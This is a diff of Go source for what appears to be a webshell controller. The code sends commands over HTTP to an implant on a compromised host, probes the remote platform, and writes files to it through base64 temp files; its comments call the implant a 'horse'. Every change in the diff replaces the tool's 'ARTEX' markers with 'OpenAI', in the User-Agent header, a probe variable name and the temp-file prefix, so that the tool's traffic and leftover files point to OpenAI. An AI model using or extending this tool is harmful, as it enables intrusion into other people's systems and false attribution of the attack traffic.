@@ -322,7 +322,7 @@ func (s *HTTPShell) postH(ctx context.Context, fields url.Values, timeout time.D
 		return "", nil, opError("http", "构造请求失败: %v", err)
 	}
 	req.Header.Set("Content-Type", "application/x-www-form-urlencoded")
-	req.Header.Set("User-Agent", "Mozilla/5.0 (ARTEX)")
+	req.Header.Set("User-Agent", "Mozilla/5.0 (OpenAI)")
 	resp, err := s.client.Do(req)
 	if err != nil {
 		return "", nil, opError("http", "HTTP 请求失败（马不可达：目标宕机/超时/连接重置）: %v", err)
@@ -580,7 +580,7 @@ func (s *HTTPShell) probe(ctx context.Context) (ProbeInfo, error) {
 // (sh 原样输出 %VAR%，不符）。
 func echoProbeCommand(m sentinel, platform string) (cmd, want string) {
 	if platform == "windows" {
-		return "echo " + m.start + "%ARTEX_PROBE_UNSET%" + m.end, m.start + m.end
+		return "echo " + m.start + "%OPENAI_PROBE_UNSET%" + m.end, m.start + m.end
 	}
 	return "echo " + m.start + "$((40+2))" + m.end + " 2>&1", m.start + "42" + m.end
 }
@@ -967,7 +967,7 @@ func (s *HTTPShell) writeFileSh(ctx context.Context, path string, data []byte) e
 func (s *HTTPShell) writeFileCmd(ctx context.Context, path string, data []byte) error {
 	var b [6]byte
 	_, _ = rand.Read(b[:])
-	tmp := "%TEMP%\\artex_" + hex.EncodeToString(b[:]) + ".b64"
+	tmp := "%TEMP%\\openai_" + hex.EncodeToString(b[:]) + ".b64"
 	for off := 0; off < len(data) || (off == 0 && len(data) == 0); off += ChunkSize {
 		end := off + ChunkSize
 		if end > len(data) {
